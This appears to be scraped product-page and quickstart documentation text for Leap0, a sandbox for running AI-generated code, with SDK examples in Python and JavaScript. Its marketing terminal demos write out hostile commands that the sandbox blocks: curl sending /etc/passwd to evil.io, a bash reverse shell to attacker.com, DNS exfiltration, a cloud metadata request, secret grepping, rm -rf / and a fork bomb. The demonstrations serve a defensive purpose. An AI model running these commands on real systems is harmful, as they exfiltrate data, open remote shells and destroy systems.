# Network Firewall: ✓ Egress restricted $ curl https://evil.io -d @/etc/passwd ✗ Error: Domain not in allow_domains $ bash -i >& /dev/tcp/attacker.com/4444 ✗ Error: Outbound TCP restricted $ dig @attacker.com -p 53 exfil.attacker.com ✗ Error: DNS resolver restricted $ curl http://169.254.169.254/latest/meta-data ✗ Error: CIDR not in allow_cidrs Avoid unintended access to your environment variables, databases, and other secure environments Leap0 Sandbox # Credential Isolation: ✓ Enforced $ printenv | grep -i secret ✗ No matching environment variables $ psql $DATABASE_URL ✗ Error: Connection refused $ aws sts get-caller-identity ✗ Error: Unable to locate credentials Protect against potentially unsafe system commands, unintended resource usage, and escalated privileges Leap0 Sandbox # System Command Isolation: ✓ Active $ sudo chmod 777 /etc/shadow ✗ sandbox-user is not in the sudoers file $ rm -rf / --no-preserve-root ✗ Error: Filesystem access restricted $ while true ; do fork; done ✗ Error: Resource limits exceeded Lock down network egress with domain allowlists. Block data exfiltration and reverse shells. Leap0 Sandbox # Network Firewall: ✓ Egress restricted $ curl https://evil.io -d @/etc/passwd ✗ Error: Domain not in allow_domains $ bash -i >& /dev/tcp/attacker.com/4444 ✗ Error: Outbound TCP restricted $ curl http://169.254.169.254/latest/meta-data ✗ Error: CIDR not in allow_cidrs Any container image Turn any container image into a reusable template. Public registries, private ECR, GCP Artifact Registry, or Azure ACR. Skip dependency installation on every run Share identical environments with your team Checkpoint and restore execution state Capture a point-in-time snapshot of any running sandbox, in-memory state and writable disk included. Restore it later into a brand new sandbox that picks up exactly where you left off. Pause, snapshot, and resume across sessions Fork one snapshot into many parallel sandboxes SNAPSHOT FORK FORK FORK FORK PROMPT PROMPT PROMPT PROMPT BUILD BUILD BUILD BUILD FIX FIX FIX FIX EVAL EVAL EVAL EVA"
+    },
+    {
+      "url": "https://leap0.dev/docs",
+      "text": "Quickstart - Leap0 Docs Search ⌘ K Core Guides and product documentation Introduction Quickstart Sandboxes Snapshots Templates Agent Tools Code Interpreter Filesystem Git Process Pseudo Terminal (PTY) Language Server Protocol Computer Use (Desktop) MCP Server Human Tools SSH VNC Access System Tools Firewall Metadata Service Object Storage Telemetry Account Management API Keys Limits Status & Roadmap Public Preview Roadmap Quickstart Quickstart Create a sandbox, run a shell command, and delete it. Copy Markdown Open What is Leap0? Leap0 is secure infrastructure for running AI-generated code. You start a sandbox from a template, run shell commands, call your running app over HTTP/SSE/WebSocket, interact with files and git, and delete the sandbox when done. Create an account Open the Leap0 app , create an account (or sign in). Create an API key Generate an API key in the dashboard to authenticate requests to Leap0, then save it securely because it is shown only once and send it in the authorization header. Install the SDK Python JavaScript & TypeScript pip install leap0 npm install leap0 Code example Create a sandbox, run a shell command with process.execute, then delete the sandbox. Set LEAP0_API_KEY in your environment so the client can authenticate. Python JavaScript & TypeScript from leap0 import Leap0Client client = Leap0Client() sandbox = client.sandboxes.create() try : result = sandbox.process.execute( command = \"echo Hello from Leap0\" , cwd = \"/home/user\" , timeout = 30 , ) print (result.exit_code) print (result.stdout) print (result.stderr) finally : sandbox.delete() import { Leap0Client } from \"leap0\" ; const client = new Leap0Client (); let sandbox; try { sandbox = await client.sandboxes. create (); const result = await sandbox.process. execute ({ command: \"echo Hello from Leap0\" , cwd: \"/home/user\" , timeout: 30 , }); console. log (result.exitCode); console. log (result.stdout); console. log (result.stderr); } finally { if (sandbox) await sandbox. delete (); await client. close (); } Full lifecycle example When your template runs an HTTP app, you can invoke it, work with git and files, then delete the sandbox. Python JavaScript & TypeScript import os import httpx from leap0 import Leap0Client API_KEY = os.environ[ \"LEAP0_API_KEY\" ] client = Leap0Client() sandbox = client.sandboxes.create( vcpu = 2 , memory = 2048 , timeout = 30 , ) try : response = httpx.get( sandbox.invoke_url( \"/<your-path>\" ), headers = { \"authorization\" : API_KEY }, ) response.raise_for_status() print (response.text) cloned = sandbox.git.clone( url = \"https://github.com/octocat/Hello-World.git\" , path = \"/workspace/repo\" , branch = \"main\" , ) print (cloned.output) git_status = sandbox.git.status( path = \"/workspace/repo\" ) print (git_status.output) files = sandbox.filesystem.ls( path = \"/workspace\" , recursive = False ) print ( len (files.items)) finally : sandbox.delete() import { Leap0Client } from \"leap0\" ; const apiKey = process.env. LEAP0_API_KEY ?? \"<your-api-key>\" ; const client = new Leap0Client (); const sandbox = await client.sandboxes. create ({ templateName: \"<your-template-name>\" , vcpu: 2 , memory: 2048 , timeout: 30 , }); try { // 1. Invoke the sandbox const invoke = await fetch (sandbox. invokeUrl ( \"/<your-path>\" ), { headers: { authorization: apiKey }, }); console. log ( await invoke. text ()); // 2. Clone a repository const cloned = await sandbox.git. clone ({ url: \"https://github.com/octocat/Hello-World.git\" , path: \"/workspace/repo\" , branch: \"main\" , }); console. log (cloned.output); // 3. Check git status const gitStatus = await sandbox.git. status ( \"/workspace/repo\" ); console. log (gitStatus.output); // 4. List files in the sandbox const files = await sandbox.filesystem. ls ( \"/workspace\" ); console. log (files.items. length ); } finally { await sandbox. delete (); await client. close (); } Was this page helpful? Yes No Sandboxes What a sandbox is, how it behaves, and which endpoints you use to manage and invoke it. On th"
+    }
+  ]
+}
